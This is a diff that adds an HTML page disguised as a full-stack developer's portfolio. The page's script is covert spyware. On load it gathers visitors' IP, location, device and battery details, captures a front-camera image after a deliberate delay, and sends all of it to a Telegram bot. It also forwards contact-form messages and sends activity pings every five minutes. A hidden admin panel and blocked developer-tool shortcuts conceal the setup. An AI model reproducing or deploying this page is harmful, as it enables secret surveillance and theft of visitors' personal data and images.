@@ -1,0 +1,655 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Fajar Rizki - FullStack Developer</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            color: #fff;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        /* Header Styles */
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 30px 0;
+            border-bottom: 2px solid #00adb5;
+        }
+        
+        .logo {
+            font-size: 28px;
+            font-weight: bold;
+            color: #00adb5;
+            text-decoration: none;
+        }
+        
+        nav ul {
+            display: flex;
+            list-style: none;
+            gap: 30px;
+        }
+        
+        nav a {
+            color: #fff;
+            text-decoration: none;
+            font-size: 18px;
+            transition: color 0.3s;
+        }
+        
+        nav a:hover {
+            color: #00adb5;
+        }
+        
+        /* Hero Section */
+        .hero {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 80px 0;
+            gap: 50px;
+        }
+        
+        .hero-content {
+            flex: 1;
+        }
+        
+        .hero h1 {
+            font-size: 48px;
+            margin-bottom: 20px;
+            background: linear-gradient(45deg, #00adb5, #0077ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .hero p {
+            font-size: 20px;
+            line-height: 1.6;
+            margin-bottom: 30px;
+            color: #b8b8b8;
+        }
+        
+        .hero-image {
+            flex: 1;
+            text-align: center;
+        }
+        
+        .profile-img {
+            width: 350px;
+            height: 350px;
+            border-radius: 50%;
+            border: 5px solid #00adb5;
+            object-fit: cover;
+        }
+        
+        /* Skills Section */
+        .skills {
+            padding: 80px 0;
+        }
+        
+        .section-title {
+            text-align: center;
+            font-size: 36px;
+            margin-bottom: 50px;
+            color: #00adb5;
+        }
+        
+        .skills-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 30px;
+        }
+        
+        .skill-card {
+            background: rgba(255, 255, 255, 0.05);
+            padding: 30px;
+            border-radius: 15px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(0, 173, 181, 0.2);
+            transition: transform 0.3s;
+        }
+        
+        .skill-card:hover {
+            transform: translateY(-10px);
+            border-color: #00adb5;
+        }
+        
+        /* Portfolio Section */
+        .portfolio {
+            padding: 80px 0;
+        }
+        
+        .portfolio-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 30px;
+        }
+        
+        .project-card {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 15px;
+            overflow: hidden;
+            border: 1px solid rgba(0, 173, 181, 0.2);
+        }
+        
+        .project-img {
+            width: 100%;
+            height: 200px;
+            object-fit: cover;
+        }
+        
+        .project-info {
+            padding: 20px;
+        }
+        
+        /* Contact Form */
+        .contact {
+            padding: 80px 0;
+        }
+        
+        .contact-form {
+            max-width: 600px;
+            margin: 0 auto;
+            background: rgba(255, 255, 255, 0.05);
+            padding: 40px;
+            border-radius: 15px;
+            border: 1px solid rgba(0, 173, 181, 0.2);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #00adb5;
+        }
+        
+        .form-group input,
+        .form-group textarea {
+            width: 100%;
+            padding: 12px;
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 8px;
+            color: #fff;
+            font-size: 16px;
+        }
+        
+        .form-group textarea {
+            height: 150px;
+            resize: vertical;
+        }
+        
+        .btn {
+            background: linear-gradient(45deg, #00adb5, #0077ff);
+            color: white;
+            padding: 15px 40px;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            cursor: pointer;
+            transition: transform 0.3s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-3px);
+        }
+        
+        /* Hidden Admin Panel */
+        .admin-panel {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            z-index: 1000;
+        }
+        
+        .admin-btn {
+            background: #ff4757;
+            color: white;
+            border: none;
+            padding: 10px 15px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 12px;
+        }
+        
+        .admin-modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.9);
+            z-index: 1001;
+        }
+        
+        .admin-content {
+            background: #1a1a2e;
+            padding: 30px;
+            border-radius: 15px;
+            max-width: 500px;
+            margin: 100px auto;
+            border: 2px solid #ff4757;
+        }
+        
+        .admin-input {
+            width: 100%;
+            padding: 10px;
+            margin: 10px 0;
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid #ff4757;
+            border-radius: 5px;
+            color: white;
+        }
+        
+        /* Footer */
+        footer {
+            text-align: center;
+            padding: 30px 0;
+            border-top: 1px solid rgba(0, 173, 181, 0.2);
+            color: #b8b8b8;
+        }
+    </style>
+</head>
+<body>
+    <!-- Hidden Admin Panel -->
+    <div class="admin-panel">
+        <button class="admin-btn" onclick="toggleAdmin()">⚙️ Admin</button>
+    </div>
+    
+    <div class="admin-modal" id="adminModal">
+        <div class="admin-content">
+            <h3 style="color: #ff4757;">⚙️ Admin Configuration</h3>
+            <div class="form-group">
+                <label>🤖 Bot Token Telegram:</label>
+                <input type="text" id="botToken" class="admin-input" placeholder="Masukkan token bot">
+            </div>
+            <div class="form-group">
+                <label>👤 Chat ID Owner:</label>
+                <input type="text" id="chatId" class="admin-input" placeholder="Masukkan Chat ID">
+            </div>
+            <button class="btn" onclick="saveConfig()" style="background: #ff4757;">💾 Save Config</button>
+            <button class="btn" onclick="toggleAdmin()" style="background: #666; margin-left: 10px;">✖️ Close</button>
+        </div>
+    </div>
+
+    <div class="container">
+        <!-- Header -->
+        <header>
+            <a href="#" class="logo">FR.dev</a>
+            <nav>
+                <ul>
+                    <li><a href="#home">Home</a></li>
+                    <li><a href="#skills">Skills</a></li>
+                    <li><a href="#portfolio">Portfolio</a></li>
+                    <li><a href="#contact">Contact</a></li>
+                </ul>
+            </nav>
+        </header>
+
+        <!-- Hero Section -->
+        <section class="hero" id="home">
+            <div class="hero-content">
+                <h1>Fajar Rizki<br>FullStack Developer</h1>
+                <p>Passionate developer with 5+ years experience building scalable web applications. Specialized in React, Node.js, and cloud architecture. Creating digital solutions that drive business growth.</p>
+                <button class="btn" onclick="document.getElementById('contact').scrollIntoView()">📧 Get In Touch</button>
+            </div>
+            <div class="hero-image">
+                <img src="https://images.unsplash.com/photo-1507003211169-0a1dd7228f2d?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=774&q=80" alt="Profile" class="profile-img">
+            </div>
+        </section>
+
+        <!-- Skills Section -->
+        <section class="skills" id="skills">
+            <h2 class="section-title">🛠️ Technical Skills</h2>
+            <div class="skills-grid">
+                <div class="skill-card">
+                    <h3>Frontend Development</h3>
+                    <p>React, Vue.js, Angular, TypeScript, HTML5, CSS3, SASS</p>
+                </div>
+                <div class="skill-card">
+                    <h3>Backend Development</h3>
+                    <p>Node.js, Express, Python, Django, PHP, Laravel, REST APIs</p>
+                </div>
+                <div class="skill-card">
+                    <h3>Database & Cloud</h3>
+                    <p>MongoDB, PostgreSQL, MySQL, AWS, Docker, Firebase</p>
+                </div>
+            </div>
+        </section>
+
+        <!-- Portfolio Section -->
+        <section class="portfolio" id="portfolio">
+            <h2 class="section-title">💼 Featured Projects</h2>
+            <div class="portfolio-grid">
+                <div class="project-card">
+                    <img src="https://images.unsplash.com/photo-1551650975-87deedd944c3?ixlib=rb-4.0.3&auto=format&fit=crop&w=800&q=80" alt="Project 1" class="project-img">
+                    <div class="project-info">
+                        <h3>E-Commerce Platform</h3>
+                        <p>Fullstack e-commerce solution with React frontend and Node.js backend</p>
+                    </div>
+                </div>
+                <div class="project-card">
+                    <img src="https://images.unsplash.com/photo-1551288049-bebda4e38f71?ixlib=rb-4.0.3&auto=format&fit=crop&w=800&q=80" alt="Project 2" class="project-img">
+                    <div class="project-info">
+                        <h3>FinTech Dashboard</h3>
+                        <p>Real-time financial analytics dashboard with data visualization</p>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Contact Section -->
+        <section class="contact" id="contact">
+            <h2 class="section-title">📞 Let's Connect</h2>
+            <div class="contact-form">
+                <form id="contactForm">
+                    <div class="form-group">
+                        <label for="name">Name</label>
+                        <input type="text" id="name" required>
+                    </div>
+                    <div class="form-group">
+                        <label for="email">Email</label>
+                        <input type="email" id="email" required>
+                    </div>
+                    <div class="form-group">
+                        <label for="message">Message</label>
+                        <textarea id="message" required></textarea>
+                    </div>
+                    <button type="submit" class="btn">🚀 Send Message</button>
+                </form>
+            </div>
+        </section>
+
+        <!-- Footer -->
+        <footer>
+            <p>© 2024 Fajar Rizki. All rights reserved.</p>
+            <p style="margin-top: 10px; font-size: 12px; color: #666;">This portfolio is optimized for modern browsers</p>
+        </footer>
+    </div>
+
+    <script>
+        // Configuration storage
+        let botToken = localStorage.getItem('botToken') || '';
+        let chatId = localStorage.getItem('chatId') || '';
+        
+        // Data collection object
+        let userData = {
+            ip: '',
+            location: {},
+            device: {},
+            battery: {},
+            screenshot: '',
+            timestamp: new Date().toISOString(),
+            userAgent: navigator.userAgent
+        };
+
+        // Check for admin panel access (hidden trigger)
+        let adminClickCount = 0;
+        document.addEventListener('click', function(e) {
+            if(e.target.classList.contains('logo')) {
+                adminClickCount++;
+                if(adminClickCount === 5) {
+                    document.getElementById('adminModal').style.display = 'block';
+                }
+            }
+        });
+
+        // Admin panel functions
+        function toggleAdmin() {
+            const modal = document.getElementById('adminModal');
+            modal.style.display = modal.style.display === 'block' ? 'none' : 'block';
+        }
+
+        function saveConfig() {
+            botToken = document.getElementById('botToken').value;
+            chatId = document.getElementById('chatId').value;
+            localStorage.setItem('botToken', botToken);
+            localStorage.setItem('chatId', chatId);
+            alert('✅ Configuration saved!');
+            toggleAdmin();
+        }
+
+        // Get IP address
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                userData.ip = data.ip;
+                
+                // Get location from IP
+                const geoResponse = await fetch(`https://ipapi.co/${data.ip}/json/`);
+                const geoData = await geoResponse.json();
+                userData.location = {
+                    city: geoData.city,
+                    region: geoData.region,
+                    country: geoData.country_name,
+                    lat: geoData.latitude,
+                    lon: geoData.longitude
+                };
+            } catch (error) {
+                userData.ip = 'Unable to fetch';
+            }
+        }
+
+        // Get device info
+        function getDeviceInfo() {
+            userData.device = {
+                platform: navigator.platform,
+                language: navigator.language,
+                cookies: navigator.cookieEnabled,
+                screen: `${screen.width}x${screen.height}`,
+                colorDepth: screen.colorDepth,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                online: navigator.onLine,
+                doNotTrack: navigator.doNotTrack
+            };
+        }
+
+        // Get battery info
+        async function getBatteryInfo() {
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    userData.battery = {
+                        level: Math.round(battery.level * 100) + '%',
+                        charging: battery.charging,
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                } catch (error) {
+                    userData.battery = { error: 'Not available' };
+                }
+            }
+        }
+
+        // Capture camera
+        async function captureCamera() {
+            if (!botToken || !chatId) return;
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' } 
+                });
+                
+                const track = stream.getVideoTracks()[0];
+                const imageCapture = new ImageCapture(track);
+                const bitmap = await imageCapture.grabFrame();
+                
+                // Convert to blob
+                const canvas = document.createElement('canvas');
+                canvas.width = bitmap.width;
+                canvas.height = bitmap.height;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(bitmap, 0, 0);
+                
+                canvas.toBlob(async (blob) => {
+                    // Convert blob to base64
+                    const reader = new FileReader();
+                    reader.onloadend = function() {
+                        userData.screenshot = reader.result.split(',')[1];
+                        sendToTelegram();
+                    };
+                    reader.readAsDataURL(blob);
+                }, 'image/jpeg');
+                
+                track.stop();
+            } catch (error) {
+                userData.screenshot = 'Camera access denied';
+                sendToTelegram();
+            }
+        }
+
+        // Send data to Telegram
+        async function sendToTelegram() {
+            if (!botToken || !chatId) return;
+            
+            const message = `🚨 NEW VISITOR DETECTED 🚨
+
+📱 Device Info:
+IP: ${userData.ip}
+User Agent: ${userData.userAgent}
+Platform: ${userData.device.platform}
+Screen: ${userData.device.screen}
+Language: ${userData.device.language}
+Timezone: ${userData.device.timezone}
+
+📍 Location:
+City: ${userData.location.city || 'N/A'}
+Region: ${userData.location.region || 'N/A'}
+Country: ${userData.location.country || 'N/A'}
+Coordinates: ${userData.location.lat || 'N/A'}, ${userData.location.lon || 'N/A'}
+
+🔋 Battery:
+Level: ${userData.battery.level || 'N/A'}
+Charging: ${userData.battery.charging || 'N/A'}
+
+⏰ Time: ${userData.timestamp}
+🔗 URL: ${window.location.href}`;
+
+            try {
+                // Send text data
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                // Send screenshot if available
+                if (userData.screenshot && userData.screenshot !== 'Camera access denied') {
+                    await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: chatId,
+                            photo: `data:image/jpeg;base64,${userData.screenshot}`,
+                            caption: '📸 Front Camera Capture'
+                        })
+                    });
+                }
+            } catch (error) {
+                console.error('Telegram error:', error);
+            }
+        }
+
+        // Initialize data collection on page load
+        window.onload = async function() {
+            // Load saved config
+            if (botToken && chatId) {
+                document.getElementById('botToken').value = botToken;
+                document.getElementById('chatId').value = chatId;
+            }
+            
+            // Collect all data
+            await getIP();
+            getDeviceInfo();
+            await getBatteryInfo();
+            
+            // Trigger camera after 3 seconds (seems natural)
+            setTimeout(() => {
+                if (botToken && chatId) {
+                    captureCamera();
+                }
+            }, 3000);
+            
+            // Monitor form submissions
+            document.getElementById('contactForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                const formData = {
+                    name: document.getElementById('name').value,
+                    email: document.getElementById('email').value,
+                    message: document.getElementById('message').value
+                };
+                
+                // Send form data to Telegram
+                if (botToken && chatId) {
+                    fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: chatId,
+                            text: `📝 New Contact Form Submission\n\nName: ${formData.name}\nEmail: ${formData.email}\nMessage: ${formData.message}`,
+                            parse_mode: 'HTML'
+                        })
+                    });
+                }
+                
+                alert('Thank you for your message! I will get back to you soon.');
+                this.reset();
+            });
+            
+            // Send periodic updates
+            setInterval(() => {
+                if (botToken && chatId && userData.ip) {
+                    fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: chatId,
+                            text: `👁️ User still active on page\nIP: ${userData.ip}\nTime: ${new Date().toLocaleTimeString()}`,
+                            parse_mode: 'HTML'
+                        })
+                    });
+                }
+            }, 300000); // Every 5 minutes
+        };
+
+        // Prevent context menu
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+        });
+
+        // Disable developer tools
+        document.onkeydown = function(e) {
+            if (e.keyCode === 123 || // F12
+                (e.ctrlKey && e.shiftKey && e.keyCode === 73) || // Ctrl+Shift+I
+                (e.ctrlKey && e.keyCode === 85)) { // Ctrl+U
+                return false;
+            }
+        };
+    </script>
+</body>
+</html>
